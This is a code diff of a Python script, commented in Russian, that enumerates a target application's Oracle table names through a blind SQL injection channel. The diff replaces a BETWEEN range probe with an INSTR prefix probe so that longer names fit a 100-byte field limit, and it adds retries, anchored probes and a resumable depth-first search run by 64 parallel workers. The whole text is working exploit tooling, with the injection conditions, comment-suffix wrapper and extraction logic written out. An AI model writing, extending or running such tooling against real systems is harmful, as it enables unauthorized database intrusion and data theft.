@@ -1,16 +1,21 @@
 """Перечисление таблиц схемы приложения через слепой канал.
 
-Имя таблицы не читается напрямую: адрес для посимвольного извлечения не
-помещается в лимит поля вместе с проверкой знака. Вместо этого проверяется
-существование префикса — имена, попадающие в диапазон [P+c, P+c+1), где c —
-очередной символ, и есть все имена, начинающиеся с P+c:
+Имя таблицы не читается посимвольно: адрес для извлечения не помещается в
+лимит поля вместе с проверкой знака. Вместо этого проверяется наличие
+префикса: имена, начинающиеся с P+c, и есть все имена с этим префиксом.
 
-    EXISTS(SELECT 1 FROM USER_TABLES WHERE TABLE_NAME BETWEEN 'ABC' AND 'ABD')
+Префикс проверяется вхождением в начало имени:
 
-Диапазон упорядочен, поэтому символ ищется перебором алфавита: все
-кандидаты проверяются одной волной, берутся все попавшие. Обход в глубину
-посещает каждый префикс, а имя таблицы отмечается, когда префикс совпадает
-с таблицей целиком.
+    EXISTS(SELECT 1 FROM USER_TABLES WHERE INSTR(TABLE_NAME,'ABC')=1)
+
+Такая форма держит префикс в условии один раз, поэтому в лимит поля 100 Б
+помещаются префиксы до 36 знаков — длинные имена таблиц не теряются.
+Проверка диапазоном BETWEEN ('ABC' и 'ABD') требует префикс дважды и
+обрывается на длине около 15 знаков.
+
+Символ префикса ищется перебором алфавита: все кандидаты проверяются одной
+волной, берутся все попавшие. Обход в глубину посещает каждый префикс, а
+имя таблицы отмечается, когда префикс совпадает с таблицей целиком.
 
 Обход возобновляемый: позиция в дереве префиксов сохраняется после каждого
 узла, поэтому длинный перебор можно продолжить с места обрыва.
@@ -20,6 +25,7 @@
 import json
 import os
 import sys
+import time
 from concurrent.futures import ThreadPoolExecutor
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
@@ -30,22 +36,28 @@ SUFFIX = "--"
 LIMIT = 100
 ALPHABET = list('0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ_')
 DATA = '/vercel/share/v0-project/data/grp'
-WORKERS = 160
+WORKERS = 64
 
 
-def check(cond):
+def check(cond, tries=6):
+    """Проба с повтором: оборванный запрос не должен читаться как ложь.
+
+    Проба с якорем идёт по индексу строки реестра и стоит 0,26 с, обычная
+    форма уводит запрос в полный просмотр и стоит 2 с. Якорь занимает
+    24 байта поля, поэтому длинные условия приходится проверять без него.
+    """
     if len(PREFIX + cond + SUFFIX) > LIMIT:
         raise ValueError('условие не помещается в лимит поля (%d B)' % len(PREFIX + cond + SUFFIX))
-    return truth(cond, anchored=False)
+    for attempt in range(tries):
+        value = truth(cond, anchored=True)
+        if value is not None:
+            return value
+        time.sleep(0.5)
+    raise RuntimeError('проба без ответа: %s' % cond[:70])
 
 
-def next_char(ch):
-    return chr(ord(ch) + 1)
-
-
-def prefix_cond(prefix, ch):
-    return ("EXISTS(SELECT 1 FROM USER_TABLES WHERE TABLE_NAME BETWEEN '%s' AND '%s')"
-            % (prefix + ch, prefix + next_char(ch)))
+def prefix_cond(prefix):
+    return "EXISTS(SELECT 1 FROM USER_TABLES WHERE INSTR(TABLE_NAME,'%s')=1)" % prefix
 
 
 def name_cond(name):
@@ -56,7 +68,7 @@ def children(prefix):
     """Символы, продолжающие префикс: одна волна проб по всему алфавиту."""
     def one(ch):
         try:
-            return ch, bool(check(prefix_cond(prefix, ch)))
+            return ch, bool(check(prefix_cond(prefix + ch)))
         except ValueError:
             return ch, False
 
@@ -120,7 +132,6 @@ def main():
             print('  %s (%d)' % (child, len(state['names'])), flush=True)
         state['stack'].append([child, 0])
         save_state(state)
-        print('  узел %s (%d листьев)' % (child, len(state['names'])), flush=True)
 
     print('таблиц: %d' % len(state['names']), flush=True)
     save_state(state)
